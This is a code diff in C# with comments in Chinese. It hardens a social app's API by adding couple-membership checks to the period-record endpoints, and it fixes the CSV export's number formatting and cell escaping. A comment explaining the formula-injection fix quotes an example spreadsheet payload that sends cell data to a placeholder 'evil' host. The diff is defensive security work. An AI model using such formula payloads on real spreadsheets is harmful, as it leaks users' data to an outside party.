@@ -234,6 +234,9 @@ public static class SocialApi
         pd.MapGet("", (AppDbContext db, HttpContext ctx, [FromServices] CoupleScope couple) =>
         {
             var uid = ApiKit.MeId(ctx);
+            // 【2026-12-04 中期整理修】经期属情侣域敏感数据：原来只按「目标是不是情侣角色」过滤，
+            // 不校验调用者自己是不是那两个人 —— 任何 period.use 持有者都能读写情侣双方的经期记录。
+            if (!couple.SelfIsMember()) return ApiKit.Forbidden("仅情侣双方可用");
             var uids = couple.MemberUids();
             var rows = db.PeriodRecords.Where(x => uids.Contains(x.UserId))
                 .OrderByDescending(x => x.StartDate).Take(48).ToList();
@@ -268,6 +271,9 @@ public static class SocialApi
         pd.MapPost("", (PeriodReq req, AppDbContext db, HttpContext ctx, [FromServices] CoupleScope couple) =>
         {
             var uid = ApiKit.MeId(ctx);
+            // 【2026-12-04 中期整理修】经期属情侣域敏感数据：原来只按「目标是不是情侣角色」过滤，
+            // 不校验调用者自己是不是那两个人 —— 任何 period.use 持有者都能读写情侣双方的经期记录。
+            if (!couple.SelfIsMember()) return ApiKit.Forbidden("仅情侣双方可用");
             var start = ApiKit.ParseDate(req.StartDate) ?? throw new ApiBadRequest("请选择开始日期");
             var end = ApiKit.ParseDate(req.EndDate);
             if (end is not null && end < start) throw new ApiBadRequest("结束日期不能早于开始日期");
@@ -286,6 +292,9 @@ public static class SocialApi
 
         pd.MapPut("/{id:int}", (int id, PeriodReq req, AppDbContext db, HttpContext ctx, [FromServices] CoupleScope couple) =>
         {
+            // 【2026-12-04 中期整理修】经期属情侣域敏感数据：原来只按「目标是不是情侣角色」过滤，
+            // 不校验调用者自己是不是那两个人 —— 任何 period.use 持有者都能读写情侣双方的经期记录。
+            if (!couple.SelfIsMember()) return ApiKit.Forbidden("仅情侣双方可用");
             var uids = couple.MemberUids();
             var r = db.PeriodRecords.FirstOrDefault(x => x.Id == id && uids.Contains(x.UserId))
                     ?? throw new ApiBadRequest("记录不存在或已删除");
@@ -301,6 +310,9 @@ public static class SocialApi
 
         pd.MapDelete("/{id:int}", (int id, AppDbContext db, HttpContext ctx, [FromServices] CoupleScope couple) =>
         {
+            // 【2026-12-04 中期整理修】经期属情侣域敏感数据：原来只按「目标是不是情侣角色」过滤，
+            // 不校验调用者自己是不是那两个人 —— 任何 period.use 持有者都能读写情侣双方的经期记录。
+            if (!couple.SelfIsMember()) return ApiKit.Forbidden("仅情侣双方可用");
             var uids = couple.MemberUids();
             var r = db.PeriodRecords.FirstOrDefault(x => x.Id == id && uids.Contains(x.UserId));
             if (r is null) return ApiKit.NotFound("记录不存在或已删除");
@@ -492,7 +504,10 @@ public static class SocialApi
             var gnames = db.ExpenseGroups.Where(gr => gr.UserId == uid).ToDictionary(gr => gr.Id, gr => gr.Name);
             sb.AppendLine("日期时间,方向,分类,金额,备注,条目");
             foreach (var x in db.Expenses.Where(x => x.UserId == uid).OrderBy(x => x.OccurDate))
-                sb.AppendLine($"{ApiKit.Minute(x.OccurDate)},{(x.Type == "in" ? "收入" : "支出")},{Csv(x.Category)},{x.Amount},{Csv(x.Note)},{Csv(x.GroupId is int gid ? gnames.GetValueOrDefault(gid, "") : "")}");
+                // 【2026-12-04 中期整理修】金额显式 InvariantCulture：原来直接 `{x.Amount}`，
+                // 小数点符号跟着进程当前文化走（SiteClock.Init 会设 zh-CN 所以本地是 '.'，
+                // 但换文化/换机器就是 ','），而 CSV 的分隔符本身就是逗号 —— 金额带逗号会直接错列。
+                sb.AppendLine($"{ApiKit.Minute(x.OccurDate)},{(x.Type == "in" ? "收入" : "支出")},{Csv(x.Category)},{x.Amount.ToString(System.Globalization.CultureInfo.InvariantCulture)},{Csv(x.Note)},{Csv(x.GroupId is int gid ? gnames.GetValueOrDefault(gid, "") : "")}");
             return ApiKit.Ok(new
             {
                 filename = $"记账-{DateTime.Now:yyyyMMdd}.csv",
@@ -515,9 +530,22 @@ public static class SocialApi
         return (next, (next - today).Days);
     }
 
+    /// <summary>
+    /// CSV 单元格转义（2026-12-04 中期整理补了两处）。
+    ///
+    /// ① **公式注入**：以 `=` `+` `-` `@` 开头的值在 Excel / WPS 里会被当公式执行
+    ///    （如 `=HYPERLINK("http://evil/?d="&A1)` 把表格内容外带出去）。备注、分类都是用户可填的，
+    ///    所以必须把这类前缀转义掉 —— 惯例是前面加一个单引号，Excel 会把它当纯文本。
+    /// ② **`\r` 没被处理**：原来只判了 `\n`，只含 `\r` 的字段（老式 Mac 换行、或用户粘贴进来的）
+    ///    不会加引号，会直接把行结构撑坏。
+    /// </summary>
     private static string Csv(string? s)
     {
         var v = (s ?? "").Replace("\"", "\"\"");
-        return v.Contains(',') || v.Contains('"') || v.Contains('\n') ? $"\"{v}\"" : v;
+        // 公式注入防护：只看第一个字符（前后空白先剥掉再判，Excel 会忽略前导空格）
+        var trimmed = v.TrimStart();
+        if (trimmed.Length > 0 && trimmed[0] is '=' or '+' or '-' or '@')
+            v = "'" + v;
+        return v.Contains(',') || v.Contains('"') || v.Contains('\n') || v.Contains('\r') ? $"\"{v}\"" : v;
     }
 }
